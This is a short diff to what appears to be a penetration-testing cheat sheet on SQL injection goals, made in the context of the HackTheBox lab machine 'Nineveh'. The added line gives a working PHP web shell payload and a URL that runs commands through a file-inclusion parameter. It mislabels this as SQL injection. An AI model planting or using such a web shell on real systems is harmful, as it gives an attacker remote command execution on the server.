@@ -3,6 +3,7 @@
 * To attack on non-validated user inputs
 * To know the database
 * To execute remote code
+* **SQL injection for PHP, can put in HTML textbox: `<?php echo system($_REQUEST["cmd"]); ?>`** . Then execute with custom cmd `http://nineveh.htb/department/manage.php?notes=/var/tmp/ninevehNotes.php&cmd=uname`
 
 ## 1. Authentication Bypass
 Attack on non-validated username and password
